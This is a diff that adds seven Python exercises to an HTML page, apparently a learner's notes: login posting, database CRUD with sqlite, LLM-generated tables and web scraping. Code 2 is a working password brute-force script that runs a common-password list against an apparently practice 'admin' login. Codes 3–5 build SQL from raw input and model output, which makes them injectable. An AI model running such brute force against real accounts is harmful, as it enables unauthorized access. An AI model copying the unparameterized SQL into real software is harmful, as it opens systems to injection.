@@ -295,5 +295,197 @@ def greet_person(name):  # הגדרת פונקציה<br>
 greet_person("Alice")<br>
 greet_person("Bob")
 </code></p>
+
+<h1>code 1</h1>
+<p><code>
+from bs4 import BeautifulSoup
+import requests
+URL = "https://hack-yourself-first.com/Account/Login"
+data= {"email": "shalom@hotmail.com","Password":"qazwsx" }
+html_data= requests.post(URL,data)
+soup = BeautifulSoup(html_data.text, 'html.parser')
+paragraphs = soup.find_all('p')
+for paragraph in paragraphs:
+        print(paragraph.text)
+</code></p>
+
+<h1>code 2</h1>
+<p><code>
+import requests
+URL1 = "https://loginbruteforce.onrender.com"
+URL2 = "https://raw.githubusercontent.com/danielmiessler/SecLists/refs/heads/master/Passwords/Common-Credentials/10k-most-common.txt"
+
+html_data = requests.get(URL2).text
+for password in html_data.split("\n"):
+    print(password)
+    data = {"username": "admin", "password": password}
+    response = requests.post(URL1, data)
+    print(response)
+    if "BruteForce" not in response.text:
+        print("True")
+        print(password)
+        break
+    else:
+        print("False")
+</code></p>
+
+<h1>code 3</h1>
+<p><code>
+import APIKEY
+from google import genai
+import sqlite3
+DBFILE = "maketable.db"
+# from sql.sql import DBfile
+client = genai.Client(api_key=APIKEY.key)
+def promptcheck(prompt):
+    model = "gemini-2.0-flash"
+    response = client.models.generate_content(model=model, contents=prompt)
+    return response.text
+prompt = "make an table with the labels id ,car_name,sells_amount,production_amount and give me full 20 records on table using |. return just the table"
+table = promptcheck((prompt))
+list_table = table.split("\n")[3:-2]
+# יוצר את הטבלה
+def tabletodb(DBfile, SQL):
+    connectionDB = sqlite3.connect(DBfile)
+    #מתחברת לDB
+    cursor = connectionDB.cursor()
+    # יוצר מה שאני מריצה דרכו את הפקודות
+    cursor.execute(SQL)
+    #מריץ דרכו את הפקודה שהעבירו כפרמטר
+    connectionDB.commit()
+    #שומר את השינויים שקרו על הDB
+    connectionDB.close()
+    #לסגור את החיבור לDB
+
+# make an table with the labels id ,car_name,sells_amount,production_amount and give me just the table
+create_table_sql = """
+    CREATE TABLE IF NOT EXISTS cars (
+    id INTEGER ,
+    car_name TEXT,
+    sells_amount INTEGER,
+    production_amount INTEGER
+);
+"""
+# create table
+tabletodb(DBFILE, create_table_sql)
+for line in list_table:
+    id = int(line.split("|")[1])
+    car_name = line.split("|")[2]
+    sells_amount = int(line.split("|")[3])
+    production_amount = int(line.split("|")[4])
+    SQL = f"INSERT INTO cars VALUES ({id}, '{car_name}',{sells_amount},{production_amount})"
+    tabletodb(DBFILE, SQL)
+</code></p>
+
+<h1>code 4</h1>
+<p><code>
+import dealDB
+def add_customer():
+    firstname = input("Enter first name: ")
+    lastname = input("Enter last name: ")
+    telnum = input("Enter telnum: ")
+    email = input("Enter email: ")
+    age = input("Enter age: ")
+    ismember = input("Enter ismember: ")
+    SQL = f"""INSERT INTO customers(firstname, lastname, telnum, email, age, ismember)
+             VALUES('{firstname}', '{lastname}', '{telnum}', '{email}', '{age}', '{ismember}')"""
+    dealDB.handle_Db(dealDB.DB, SQL)
+    print("Customer added!")
+def delete_customer():
+    firstname = input("Enter first name: ")
+    email = input("Enter email: ")
+    SQL = f"DELETE FROM customers WHERE firstname = '{firstname}' AND email = '{email}'"
+    dealDB.handle_Db(dealDB.DB, SQL)
+    print("Customer deleted (if exists).")
+def show_all_customers():
+    SQL = "SELECT * FROM customers"
+    rows = dealDB.fetch_Db(dealDB.DB, SQL)
+    if rows:
+        print("\n--- Customer List ---")
+        for row in rows:
+            print(row)
+        print("---------------------\n")
+    else:
+        print("No customers found.")
+</code></p>
+
+<h1>code 5</h1>
+<p><code>
+import sqlite3
+
+DB = "customers.db"
+
+def handle_Db(DBfile, SQL):
+    connectionDB = sqlite3.connect(DBfile)
+    cursor = connectionDB.cursor()
+    cursor.execute(SQL)
+    connectionDB.commit()
+    connectionDB.close()
+
+def fetch_Db(DBfile, SQL):
+    connectionDB = sqlite3.connect(DBfile)
+    cursor = connectionDB.cursor()
+    cursor.execute(SQL)
+    rows = cursor.fetchall()
+    connectionDB.close()
+    return rows
+
+def create_table():
+    create_DB = """
+    CREATE TABLE IF NOT EXISTS customers (
+        firstname TEXT,
+        lastname TEXT,
+        telnum TEXT,
+        email TEXT,
+        age INTEGER,
+        ismember TEXT
+    )
+    """
+    handle_Db(DB, create_DB)
+</code></p>
+
+<h1>code 6</h1>
+<p><code>
+import CRM
+import dealDB
+# יוצר את הטבלה אם לא קיימת
+dealDB.create_table()
+answer = ""
+while answer != "exit":
+    answer = input("""Enter your choice:
+                    1. Add New Customer
+                    2. Delete Customer
+                    3. Show All Customer
+                    Type 'exit' to quit.
+                    """)
+    if answer == "1":
+        CRM.add_customer()
+    elif answer == "2":
+        CRM.delete_customer()
+    elif answer == "3":
+        CRM.show_all_customers()
+    else:
+        print("Invalid option. Try again.")
+</code></p>
+
+<h1>code 7</h1>
+<p><code>import requests
+from bs4 import BeautifulSoup
+
+URL = "https://keithgalli.github.io/web-scraping/webpage.html"
+def h2_pics(URL):
+    html_data = requests.get(URL).text
+    soup =BeautifulSoup(html_data,"html.parser")
+    pics = []
+    h2 = []
+    for img in soup.find_all('img'):
+        pics.append(img.get('src'))
+    for h in soup.find_all('h2'):
+        h=h.text.strip()
+        h2.append(h)
+    dict = {"Pictures": pics, "H2": h2}
+    return dict
+print(h2_pics(URL))</code></p>
+
 </body>
 </html>
